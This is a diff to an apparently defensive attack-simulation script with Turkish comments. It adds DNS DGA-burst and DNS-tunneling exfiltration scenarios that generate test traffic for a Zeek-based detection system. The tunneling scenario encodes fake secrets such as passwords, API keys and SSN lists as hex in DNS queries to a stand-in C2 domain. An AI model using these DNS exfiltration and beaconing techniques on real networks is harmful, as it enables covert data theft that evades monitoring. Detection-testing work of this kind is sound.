@@ -39,7 +39,10 @@ SCENARIO_PORT_RANGES = {
     17: (48600, 48899, "45.95.147.226"),
     18: (48900, 49199, "89.248.165.184"),
     19: (49200, 49499, "109.206.240.15"),
+    20: (49500, 49799, "185.234.217.91"),
+    21: (49800, 50099, "91.215.85.140"),
 }
+DNS_SINK_PORT = 5354
 
 _port_cursors = {
     sid: random.randint(lo, hi - 50)
@@ -284,12 +287,105 @@ def scenario_19_udp_c2_beaconing(target_host: str = TARGET_HOST, **_):
     print(f"  -> Yanıtlanan beacon: {replies}/{beacons} | Beklenen: non_http_connection_burst + LLM doğrulama")
 
 
+def _build_dns_query(fqdn: str, qtype: int = 1, txid: int = 0x1234) -> bytes:
+    q = b"".join(bytes([len(p)]) + p.encode() for p in fqdn.strip(".").split(".")) + b"\x00"
+    return struct.pack(">HHHHHH", txid, 0x0100, 1, 0, 0, 0) + q + struct.pack(">HH", qtype, 1)
+
+
+@contextlib.contextmanager
+def _raw_dns_sink(port: int, nxdomain: bool = False):
+    """Minimal UDP DNS responder (NXDOMAIN or empty NOERROR) so Zeek logs full dns.log rows."""
+    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+    sock.bind(("127.0.0.1", port))
+    sock.settimeout(0.2)
+    stop = threading.Event()
+
+    def _loop():
+        while not stop.is_set():
+            try:
+                data, addr = sock.recvfrom(4096)
+            except socket.timeout:
+                continue
+            except OSError:
+                break
+            if len(data) < 12:
+                continue
+            flags = 0x8183 if nxdomain else 0x8180
+            resp = data[:2] + struct.pack(">H", flags) + struct.pack(">HHHH", 1, 0, 0, 0) + data[12:]
+            try:
+                sock.sendto(resp, addr)
+            except OSError:
+                break
+
+    t = threading.Thread(target=_loop, daemon=True)
+    t.start()
+    try:
+        yield port
+    finally:
+        stop.set()
+        try:
+            sock.close()
+        except OSError:
+            pass
+        t.join(timeout=1.0)
+
+
+def _send_dns_queries(scenario_id: int, queries, qtype: int, nxdomain: bool, target_host: str):
+    answered = 0
+    with _raw_dns_sink(DNS_SINK_PORT, nxdomain=nxdomain):
+        for i, fqdn in enumerate(queries):
+            sock = _bind_udp_source(scenario_id)
+            sock.settimeout(0.4)
+            try:
+                sock.sendto(_build_dns_query(fqdn, qtype, 0x2000 + i), (target_host, DNS_SINK_PORT))
+                try:
+                    sock.recvfrom(512)
+                    answered += 1
+                except socket.timeout:
+                    pass
+            finally:
+                sock.close()
+            time.sleep(0.1)
+    return answered
+
+
+def scenario_20_dns_dga_burst(target_host: str = TARGET_HOST, **_):
+    ip = SCENARIO_PORT_RANGES[20][2]
+    queries = [
+        "x7q9m2k4v8p1w3z6r5.biz", "k9v2n8q4m7x1z5p3w6.ru", "m4p9x2k7q1v8n6z3t5.info",
+        "qz8w3x7v1k5m9p2n4r.top", "v3k8q1z7x5m2p9w4n6.xyz", "p7x2m9k4q8v1z6w3n5.cc",
+        "zx4k9q2m7p1v8w5n3r.biz", "w8n3v7k1q5x9m2p4z6.ru", "n2m8k4x9q1v7p3w5z6.info",
+        "r5z1w9v3k7q2x8m4p6.top", "t6p2q8x4m1k9v5w3z7.xyz", "k1v7x3q9m5p2w8z4n6.cc",
+    ]
+    print(f"\n[Senaryo 20] DNS DGA Botnet Burst ({len(queries)} NXDOMAIN) | Saldırgan IP: {ip}")
+    n = _send_dns_queries(20, queries, 1, True, target_host)
+    print(f"  -> Yanıtlanan: {n}/{len(queries)} | Beklenen: DnsWorker DGA_Botnet -> C2_Beaconing / T1568.002")
+
+
+def scenario_21_dns_tunneling_exfil(target_host: str = TARGET_HOST, **_):
+    ip = SCENARIO_PORT_RANGES[21][2]
+    queries = [
+        "4a6f686e446f6553656372657450617373776f726444756d70.9f8e7d6c5b4a3210fedcba98.c2-tunnel-exfil.net",
+        "6d61696c7365727665722d61646d696e2d63726564656e7469616c73.a1b2c3d4e5f60718293a4b5c.c2-tunnel-exfil.net",
+        "637573746f6d65725f64625f64756d705f636861726765645f7061796c6f6164.0f1e2d3c4b5a69788796a5b4.c2-tunnel-exfil.net",
+        "73736e5f6c6973745f6578706f72745f6261746368303031.deadbeefcafebabe0123456789ab.c2-tunnel-exfil.net",
+        "6170695f6b65795f736b5f6c6976655f3534333231.5a4b3c2d1e0f9a8b7c6d5e4f3a2b.c2-tunnel-exfil.net",
+        "68725f73616c6172795f737072656164736865657430.b7a69584736251403f2e1d0c9b8a.c2-tunnel-exfil.net",
+    ]
+    print(f"\n[Senaryo 21] DNS Tunneling Exfiltration ({len(queries)} TXT) | Saldırgan IP: {ip}")
+    n = _send_dns_queries(21, queries, 16, False, target_host)
+    print(f"  -> Yanıtlanan: {n}/{len(queries)} | Beklenen: DnsWorker DNS_Tunneling_Exfil -> Exfiltration / T1048.003")
+
+
 SCENARIOS = {
     15: ("UDP Volumetric Flood (Zero-Payload)", "impact", scenario_15_udp_flood),
     16: ("TCP RST / SYN Connection Flood", "impact", scenario_16_tcp_conn_flood),
     17: ("Asymmetric Binary Exfiltration", "exfil", scenario_17_binary_exfiltration),
     18: ("Zero-Payload Stealth Port Sweep", "recon", scenario_18_stealth_port_sweep),
     19: ("Periodic Raw UDP C2 Beaconing", "c2", scenario_19_udp_c2_beaconing),
+    20: ("DNS DGA Botnet Burst", "dns", scenario_20_dns_dga_burst),
+    21: ("DNS Tunneling Exfiltration", "dns", scenario_21_dns_tunneling_exfil),
 }
 
 
@@ -299,7 +395,7 @@ def main():
     )
     parser.add_argument("scenarios", nargs="*", type=int, help="Çalıştırılacak senaryo numaraları (örn: 15 17)")
     parser.add_argument("--list", action="store_true", help="Mevcut NetFlow senaryolarını listeler")
-    parser.add_argument("--category", choices=["impact", "exfil", "recon", "c2"], help="Kategoriye göre çalıştır")
+    parser.add_argument("--category", choices=["impact", "exfil", "recon", "c2", "dns"], help="Kategoriye göre çalıştır")
     parser.add_argument("--random", type=int, metavar="N", help="Rastgele N senaryo seç")
     parser.add_argument("--target", default=TARGET_HOST, help="Hedef IP (varsayılan 127.0.0.1)")
     parser.add_argument("--raw", action="store_true", help="Senaryo 16 için sudo Scapy ham SYN flood dener")
